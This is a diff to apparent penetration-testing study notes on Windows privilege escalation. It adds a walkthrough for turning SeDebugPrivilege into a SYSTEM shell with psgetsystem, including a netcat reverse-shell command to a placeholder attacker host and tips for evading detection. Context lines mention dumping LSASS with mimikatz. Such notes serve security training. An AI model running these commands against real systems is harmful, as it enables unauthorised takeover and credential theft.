@@ -821,7 +821,7 @@ whoami /priv
 | **SeBackupPrivilege** | Read any file regardless of its ACL | Pull SAM / SYSTEM / NTDS.dit |
 | **SeRestorePrivilege** | Write any file regardless of its ACL | Replace a binary that runs as SYSTEM |
 | **SeTakeOwnershipPrivilege** | Become the owner of any object | `takeown`, then give yourself Full Control |
-| **SeDebugPrivilege** | Open any process (even SYSTEM's) | Dump LSASS / inject into a SYSTEM process |
+| **SeDebugPrivilege** | Open any process (even SYSTEM's) | Dump LSASS / inject into a SYSTEM process / shell as SYSTEM (psgetsystem) |
 | **SeLoadDriverPrivilege** | Load a kernel driver | Load a vulnerable driver → kernel code execution |
 | **SeManageVolumePrivilege** | Full control of the volume | Give yourself write on `C:\` → DLL hijack in System32 |
 
@@ -1167,6 +1167,49 @@ mimikatz # sekurlsa::logonpasswords
 ```
 
 📌 **Explanation:** It lets you open the memory of any process, even SYSTEM's. So you can read **LSASS** and pull credentials, or inject into a process running as SYSTEM (such as `winlogon.exe`) and take its token.
+
+### From SeDebug to a shell as SYSTEM (psgetsystem)
+
+[![GitHub](https://img.shields.io/badge/GitHub-decoder--it%2Fpsgetsystem-181717?logo=github)](https://github.com/decoder-it/psgetsystem)
+
+📌 **The idea:** instead of pulling credentials from LSASS, you start a new process and tell Windows that its **parent** is a process running as SYSTEM. The new process inherits the **token** of that parent, so it runs as SYSTEM.
+
+```mermaid
+flowchart TD
+    A[A shell with SeDebugPrivilege] --> B[Pick a process running as SYSTEM<br/>such as winlogon.exe]
+    B --> C[psgetsystem opens a handle to it<br/>SeDebug gets past the ACL]
+    C --> D[CreateProcess with parent = winlogon]
+    D --> E[The new process inherited the token<br/>nt authority\system]
+```
+
+```powershell
+# 1) make sure the privilege is there (Disabled is fine, the tool enables it)
+whoami /priv | findstr SeDebugPrivilege
+
+# 2) get the PID of a process running as SYSTEM
+tasklist /fi "imagename eq winlogon.exe"
+
+# 3) load the script into the session
+. .\psgetsys.ps1
+
+# 4a) you have a desktop (RDP): open cmd as SYSTEM
+ImpersonateFromParentPid -ppid <PID> -command "C:\Windows\System32\cmd.exe" -cmdargs ""
+
+# 4b) you only have a shell: get a reverse shell as SYSTEM
+ImpersonateFromParentPid -ppid <PID> -command "C:\ProgramData\nc64.exe" -cmdargs "<ATTACKER_IP> <PORT> -e cmd.exe"
+```
+
+📌 **Explanation:** `-ppid` is the PID of the process you inherit from, `-command` is the program, and `-cmdargs` is its arguments. If it worked, the last line shows `True - pid: <PID>`.
+
+⚠️ **If it does not work:**
+- **Write the full path** in `-command`. The script does not search the PATH, so `cmd.exe` alone can fail.
+- **Do not pick a protected process** such as `csrss.exe`, or `lsass.exe` with PPL. SeDebug does not get past PPL, and `winlogon.exe` is a suitable choice.
+- **The output will not show in your shell**, because the process opens in a new console. That is why you use 4b when there is no desktop.
+- **If you are an admin and the privilege is not listed**, your shell is filtered by UAC and needs High Integrity first.
+
+🕵️ **OPSEC:** 🟡 `winlogon.exe` starting `cmd.exe` or `nc64.exe` looks abnormal in Sysmon 1, and opening the handle to it shows in Sysmon 10. The script also uses `Add-Type`, so it runs `csc.exe` and its content is recorded by ScriptBlock Logging (4104).
+
+**Source:** [SeDebugPrivilege (dollarboysushil)](https://github.com/dollarboysushil/oscp-cpts-notes/blob/main/windows-privilege-escalation/user-privileges/sedebugprivilege.md), and the original idea from [Getting SYSTEM (decoder)](https://decoder.cloud/2018/02/02/getting-system/)
 
 ---
 
@@ -2100,7 +2143,7 @@ schtasks /delete /tn evil /f
 
 # 4) SeDebug → inherit the token of a process running as SYSTEM
 . .\psgetsys.ps1
-[MyProcess]::CreateProcessFromParent((Get-Process winlogon).Id, "cmd.exe", "")
+ImpersonateFromParentPid -ppid (Get-Process winlogon)[0].Id -command "C:\Windows\System32\cmd.exe" -cmdargs ""
 ```
 
 📌 **Explanation:** Once you are a **High Integrity admin** (after UAC), reaching SYSTEM is easy because an admin can create services and tasks:
